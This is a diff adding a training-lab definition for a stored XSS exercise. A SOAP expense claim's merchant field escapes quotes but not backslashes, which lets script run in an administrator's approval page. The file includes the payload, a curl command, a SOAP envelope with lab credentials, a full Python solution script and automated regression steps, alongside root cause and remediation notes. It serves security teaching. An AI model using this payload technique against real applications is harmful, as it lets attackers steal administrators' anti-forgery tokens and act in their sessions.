@@ -1,0 +1,309 @@
+id: soap-ins-expense-approval
+order: 70
+title: An expense claim in the approver's script block
+category: soap-api
+technique: context
+api: soap
+api_entry:
+  type: SOAP API
+  endpoint: /expenses
+difficulty: insane
+summary: Expense claims arrive from the mobile app as drafts; administrators approve the claims members send them.
+description: |
+  **Expenses** lists your expense claims. Claims are created in the Halcyon mobile app and arrive as drafts; you send
+  a draft for approval from its page, and administrators review it under **Administration › Approvals**. The
+  service behind the mobile app is not on the Developers page.
+
+  This is a chain: find the service, find what the approval page does with a claim, and get your claim in front of
+  Dana.
+
+  **Objective:** read **Dana Whitfield**'s anti-forgery token (the `csrf-token` of that signed-in session). Script that shows it
+  in a dialog while Dana reviews your claim solves the lab; the solution script prints it.
+application:
+  feature: Expense approvals (Administration › Approvals)
+  route: /admin/approvals/[id]
+  method: SOAP ExpenseSync SubmitClaim → POST /expenses/:id/submit (page) → GET /admin/approvals/:id (inline script)
+vulnerable_input:
+  source: SOAP ExpenseSync SubmitClaim (named on the Expenses page, not on Developers)
+  name: Claim/Merchant
+output_context: Single-quoted JavaScript string in an inline <script> block
+sink: admin/approval.ejs — claimReview.merchant = <%- merchantJs %>; from merchantForScript() in src/routes/expenses.js
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-116
+    name: Improper Encoding or Escaping of Output
+  - id: CWE-150
+    name: Improper Neutralization of Escape, Meta, or Control Sequences
+learning_objectives:
+- Find a service from the words of a page and the naming of the other services.
+- Break out of a JavaScript string whose escaping forgets the escape character itself.
+- Chain a SOAP step with a page action so a stored value reaches an administrator later.
+prerequisites:
+- Completed "Stored XSS in a JavaScript string inside an event-handler attribute".
+- Completed a Very Hard SOAP API lab.
+accounts:
+  attacker: alex.rivera
+  victim: dana.whitfield
+completion:
+  condition: A dialog opens while Dana reviews an expense claim at /admin/approvals/<id> (the solution shows the victim's anti-forgery token in it).
+  marker: dialog
+  delivery: stored
+  victim: dana.whitfield
+  route_pattern: ^/admin/approvals/\d+$
+  victim_steps:
+  - login: victim
+  - goto: /admin/approvals
+  - clickAndWait: '#approval-list a.approval-link'
+  - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset soap-ins-expense-approval). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "soap-ins-expense-approval", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/routes/expenses.js
+  region: lab:soap-ins-expense-approval
+  vulnerable: The approval page writes the merchant into a single-quoted JavaScript string, escaping ' as \' and nothing else (ExpenseSync already refuses < and >).
+  secure: The merchant is serialised with jsonForScript (a JSON string literal safe inside a script element).
+  secure_reference: services/app/src/routes/expenses.js (#region lab:soap-ins-expense-approval, secure branch)
+  data_flow:
+  - 'Way in: /expenses says claims arrive from the mobile app through the ExpenseSync service → /soap/ExpenseSync?wsdl (named like the other services)'
+  - 'Source: SubmitClaim <Merchant>\'';alert(…)//</Merchant> → ClaimId'
+  - 'Filter: Merchant may not contain < or > (80 characters)'
+  - 'Delivery: page form POST /expenses/:id/submit → the claim is listed in Administration › Approvals'
+  - 'Sink: claimReview.merchant = ''\\'';alert(…)//''; — the backslash escapes the added backslash and the quote ends the string'
+  root_cause: |
+    The value was escaped for one character of the context and not for the escape character. In a JavaScript string the
+    backslash is itself special, so escaping the quote without escaping backslashes lets \' become \\' and close the
+    string. Refusing < and > does not make a value safe in a script.
+  remediation: |
+    Serialise values into scripts with a JSON encoder that is safe inside <script> (jsonForScript), or pass data in a
+    data attribute / JSON block and read it with textContent.
+hints:
+- The Expenses page names the service. How are the other SOAP services named and where are their WSDLs?
+- Open one of your claims as an administrator would see it — you cannot. What would a review widget need from the claim?
+- Quotes are escaped with a backslash. Is the backslash escaped?
+solution:
+  payload: \';alert(document.querySelector("meta[name=csrf-token]").content)//
+  walkthrough: |
+    1. **Way in.** **Expenses** says: "Claims you create in the Halcyon mobile app arrive here as drafts; the app
+       syncs them through the ExpenseSync service." The Developers page does not list it, but every SOAP service lives
+       at `/soap/<Name>`: `/soap/ExpenseSync?wsdl` describes `SubmitClaim` and `ListClaims`.
+    2. **Key SOAP step.** `<` and `>` in `Merchant` are refused (`Merchant is required: up to 80 characters, without <
+       or >.`). The approval page (admin-only) hands the claim to a script in a single-quoted string and escapes only
+       quotes, so `\'` becomes `\\'` and the quote ends the string:
+       ```
+       curl -s http://localhost:8280/soap/ExpenseSync -H 'Content-Type: text/xml; charset=utf-8' -H 'SOAPAction: "urn:halcyon-logistics:expense-sync:v1/SubmitClaim"' --data-binary @claim.xml
+       ```
+       ```xml
+       <?xml version="1.0" encoding="utf-8"?>
+       <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+         <soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>alex.rivera</wsse:Username><wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>
+         <soap:Body>
+       <SubmitClaim xmlns="urn:halcyon-logistics:expense-sync:v1"><Claim><Merchant>\';alert(document.querySelector("meta[name=csrf-token]").content)//</Merchant><Amount>42.50</Amount><Currency>EUR</Currency><SpentOn>2026-11-24</SpentOn><Category>Travel</Category></Claim></SubmitClaim>
+         </soap:Body>
+       </soap:Envelope>
+       ```
+       → `200` with the `ClaimId` (for example `3`).
+    3. **Page step.** Open `/expenses/3` and select **Send for approval** (`POST /expenses/3/submit`); there is no
+       API for it. Administrators are notified.
+    4. **Victim.** Dana opens the claim in **Administration › Approvals**. The page writes
+       `claimReview.merchant = '\\';alert(…)//';` and the dialog shows her anti-forgery token.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """An expense claim in the approver's script block: solution script.
+
+    Chain: the Expenses page names ExpenseSync (not listed on Developers) -> SubmitClaim with a merchant that ends the
+    approval page's JavaScript string -> Send for approval on the claim page -> Dana opens the claim in Approvals; the
+    script in the victim's browser shows the victim's anti-forgery token."""
+    LAB = 'soap-ins-expense-approval'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+
+    import html
+
+    WSSE = 'http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd'
+    PASSWORD_TEXT = 'http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText'
+    ENV = {'1.1': 'http://schemas.xmlsoap.org/soap/envelope/', '1.2': 'http://www.w3.org/2003/05/soap-envelope'}
+
+
+    def envelope(body, version='1.1', user='alex.rivera', encoding='utf-8', body_attrs=''):
+        """A SOAP envelope signed in with a WS-Security UsernameToken (account name and password)."""
+        return (f'<?xml version="1.0" encoding="{encoding}"?>\n'
+                f'<soap:Envelope xmlns:soap="{ENV[version]}">\n'
+                f'  <soap:Header><wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+                f'<wsse:Password Type="{PASSWORD_TEXT}">{PASSWORD}</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>\n'
+                f'  <soap:Body{body_attrs}>\n{body}\n  </soap:Body>\n</soap:Envelope>\n')
+
+
+    def soap_headers(action, version='1.1', charset='utf-8'):
+        if version == '1.1':
+            return {'Content-Type': f'text/xml; charset={charset}', 'SOAPAction': f'"{action}"'}
+        return {'Content-Type': f'application/soap+xml; charset={charset}; action="{action}"'}
+
+
+    def soap(session, path, action, body, version='1.1', **kw):
+        """POST one SOAP request; returns (HTTP status, answer text)."""
+        status, _, text, _ = session.send('POST', path, envelope(body, version, **kw), soap_headers(action, version))
+        return status, text
+
+
+    def field(text, name):
+        """The text of the first <name> element in a SOAP answer (or the fault string)."""
+        m = re.search(rf'<(?:[\w.-]+:)?{name}\b[^>]*>([^<]*)</', text)
+        return html.unescape(m.group(1)) if m else None
+
+
+    def fault(text):
+        return field(text, 'faultstring') or field(text, 'Text') or text[:200]
+
+    NS = 'urn:halcyon-logistics:expense-sync:v1'
+    MERCHANT = "\\';alert(document.querySelector(\"meta[name=csrf-token]\").content)//"
+
+
+    def claim(merchant):
+        return (f'<SubmitClaim xmlns="{NS}"><Claim><Merchant>{merchant}</Merchant><Amount>42.50</Amount><Currency>EUR</Currency>'
+                f'<SpentOn>2026-11-24</SpentOn><Category>Travel</Category></Claim></SubmitClaim>')
+
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. Expenses says claims arrive from the mobile app through ExpenseSync; its WSDL is at /soap/ExpenseSync?wsdl.')
+    _, _, wsdl, _ = alex.send('GET', '/soap/ExpenseSync?wsdl')
+    print('   operations:', sorted(set(re.findall(r'operation name="(\w+)"', wsdl))))
+
+    step('2. < and > are refused in Merchant; a quote and a backslash are not.')
+    status, text = soap(alex, '/soap/ExpenseSync', f'{NS}/SubmitClaim', claim('&lt;b&gt;Rail&lt;/b&gt;'))
+    print('   markup:', status, fault(text))
+    status, text = soap(alex, '/soap/ExpenseSync', f'{NS}/SubmitClaim', claim(MERCHANT))
+    claim_id = field(text, 'ClaimId')
+    print('   merchant:', status, 'claim', claim_id)
+
+    step('3. Send the draft for approval on its page (no API).')
+    alex.page(f'/expenses/{claim_id}')
+    _, url = alex.form(f'/expenses/{claim_id}/submit', {})
+    print('  ', url)
+
+    step('4. Dana opens the claim in Administration > Approvals.')
+    hits = run_victim()
+    if hits:
+        print(f"Dana's anti-forgery token: {hits[0]['message']}")
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /developers/console
+  - select:
+      selector: '#console-method'
+      value: POST
+  - fill:
+      selector: '#console-url'
+      value: /soap/ExpenseSync
+  - fill:
+      selector: '#console-headers'
+      value: |-
+        Content-Type: text/xml; charset=utf-8
+        SOAPAction: "urn:halcyon-logistics:expense-sync:v1/SubmitClaim"
+  - fill:
+      selector: '#console-body'
+      value: |-
+        <?xml version="1.0" encoding="utf-8"?>
+        <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+          <soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>alex.rivera</wsse:Username><wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>
+          <soap:Body>
+        <SubmitClaim xmlns="urn:halcyon-logistics:expense-sync:v1"><Claim><Merchant>\';alert(document.querySelector("meta[name=csrf-token]").content)//</Merchant><Amount>42.50</Amount><Currency>EUR</Currency><SpentOn>2026-11-24</SpentOn><Category>Travel</Category></Claim></SubmitClaim>
+          </soap:Body>
+        </soap:Envelope>
+  - click: '#console-send'
+  - waitFor: '#console-response[data-done="1"]'
+  - goto: /expenses/3
+  - post:
+      path: /expenses/3/submit
+      form: {}
